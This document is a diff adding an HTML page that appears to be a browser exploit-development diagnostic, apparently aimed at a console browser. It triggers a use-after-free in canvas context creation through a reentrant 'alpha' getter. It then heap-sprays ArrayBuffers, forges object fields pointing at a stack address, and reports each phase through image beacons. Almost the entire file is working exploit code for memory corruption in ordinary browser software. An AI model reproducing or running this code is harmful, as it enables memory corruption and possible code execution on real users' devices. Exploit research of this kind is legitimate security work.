@@ -1,0 +1,114 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>F4T V650 diagnostic — which read OOMs: canvas wrapper or state</title>
+</head>
+<body style="margin:0;background:#000">
+<pre id="out" style="position:fixed;inset:0;overflow:auto;margin:0;padding:8px;box-sizing:border-box;background:#000;color:#0f0;font:12px monospace;white-space:pre-wrap">F4T: V650 diagnostic — innerCtx.canvas vs innerCtx.lineWidth, which OOMs</pre>
+<script>
+'use strict';
+/*
+  F4T: V650 exact + diagnostic. f4s OOMs on innerCtx.lineWidth after AB
+  reclaim + forge. Is it the wrapper/dispatch or the state read?
+
+  Phase 0: V650 exact (bmr+alpha, 1x1, flush 600, spray 500 AB, forge u32),
+           read innerCtx.canvas (beacon CANVAS), then innerCtx.lineWidth
+           (beacon LW). If CANVAS beacons but LW OOMs -> state read OOMs.
+  Phase 1: no spray (slot Sony-zeroed, m_buffer=0), read innerCtx.lineWidth
+           direct. If OOM -> zeroed slot null deref.
+  Phase 2: same-type reclaim (spray 300 canvas contexts), read innerCtx
+           .lineWidth. f3/p635-proven stable. If works -> AB reclaim is the
+           problem, same-type is the path.
+*/
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+var _imgs = []; for (var i = 0; i < 40; i++) _imgs.push(new Image());
+var _ix = 0;
+function bk(tag, d) {
+  var img = _imgs[_ix++] || (new Image());
+  img.src = '/beacon/F4T-' + tag + '?d=' + encodeURIComponent(String(d).slice(0, 800)) + '&t=' + Date.now();
+}
+var _f64 = new ArrayBuffer(8); var _bu = new Uint32Array(_f64); var _fd = new Float64Array(_f64);
+function f2h(v) { _fd[0] = v; return (_bu[1] >>> 0).toString(16).padStart(8,'0') + (_bu[0] >>> 0).toString(16).padStart(8,'0'); }
+bk('BOOT', navigator.userAgent.slice(0, 80));
+
+var phase = parseInt(localStorage.getItem('f4t_phase') || '0', 10);
+if (phase > 2) { phase = 0; }
+bk('PHASE', String(phase));
+try { localStorage.setItem('f4t_phase', String(phase + 1)); } catch(e) {}
+
+var STACK_LO = 0xFFFC0000, STACK_HI = 0x00007FFF;
+
+function triggerUAF() {
+  var canvas = document.createElement('canvas');
+  canvas.width = 1; canvas.height = 1;
+  var innerCtx = null;
+  var uafOpts = {};
+  Object.defineProperty(uafOpts, 'alpha', { get: function() { innerCtx = canvas.getContext('2d'); return true; }});
+  var bmrCtx = canvas.getContext('bitmaprenderer', uafOpts);
+  return { canvas: canvas, innerCtx: innerCtx, bmr: bmrCtx };
+}
+
+if (phase === 0) {
+  /* V650 exact + diagnostic reads */
+  var t = triggerUAF();
+  var innerCtx = t.innerCtx;
+  bk('UAF', 'inner=' + (innerCtx ? 'OK' : 'NULL') + ' bmr=' + (t.bmr ? 'OK' : 'NULL'));
+  if (!innerCtx) { bk('FAIL', 'no inner'); }
+  else {
+    for (var f = 0; f < 600; f++) { var tmp = new ArrayBuffer(16); }
+    var abs = [], dvs = [];
+    for (var s = 0; s < 500; s++) { var ab = new ArrayBuffer(768); abs.push(ab); dvs.push(new DataView(ab)); }
+    bk('SPRAY', 'n=500');
+    for (var w = 0; w < dvs.length; w++) {
+      var dv = dvs[w];
+      dv.setUint32(112, STACK_LO, true); dv.setUint32(116, STACK_HI, true);
+      dv.setUint32(120, 1, true); dv.setUint32(124, 1, true);
+    }
+    bk('FORGED', 'm_buffer=0x7fffffffc000 m_size=1 m_cap=1');
+    /* diagnostic: canvas wrapper read first */
+    var cv = innerCtx.canvas;
+    bk('CANVAS', cv ? (cv.width + 'x' + cv.height) : 'NULL');
+    /* then state read */
+    var lw = innerCtx.lineWidth;
+    bk('LW', 'lw=' + lw + ' hex=' + f2h(lw));
+    bk('DONE0', 'phase0 complete');
+  }
+} else if (phase === 1) {
+  /* no spray — slot Sony-zeroed */
+  var t = triggerUAF();
+  var innerCtx = t.innerCtx;
+  bk('UAF', 'inner=' + (innerCtx ? 'OK' : 'NULL'));
+  if (!innerCtx) { bk('FAIL', 'no inner'); }
+  else {
+    bk('NOSPRAY', 'slot zeroed, m_buffer=0 m_size=0');
+    var lw = innerCtx.lineWidth;
+    bk('LW-NOSPRAY', 'lw=' + lw + ' hex=' + f2h(lw));
+    bk('DONE1', 'phase1 complete');
+  }
+} else if (phase === 2) {
+  /* same-type reclaim: spray 300 canvas contexts */
+  var t = triggerUAF();
+  var innerCtx = t.innerCtx;
+  bk('UAF', 'inner=' + (innerCtx ? 'OK' : 'NULL'));
+  if (!innerCtx) { bk('FAIL', 'no inner'); }
+  else {
+    for (var f = 0; f < 600; f++) { var tmp = new ArrayBuffer(16); }
+    var spray = [];
+    for (var s = 0; s < 300; s++) {
+      var c = document.createElement('canvas'); c.width = 1; c.height = 1;
+      var x = c.getContext('2d');
+      x.lineWidth = 1 + s * 0.001;
+      spray.push(c);
+    }
+    bk('SPRAY-CANVAS', 'n=300 same-type');
+    var lw = innerCtx.lineWidth;
+    bk('LW-SAMETYPE', 'lw=' + lw + ' hex=' + f2h(lw));
+    bk('DONE2', 'phase2 complete');
+  }
+}
+</script>
+</body>
+</html>
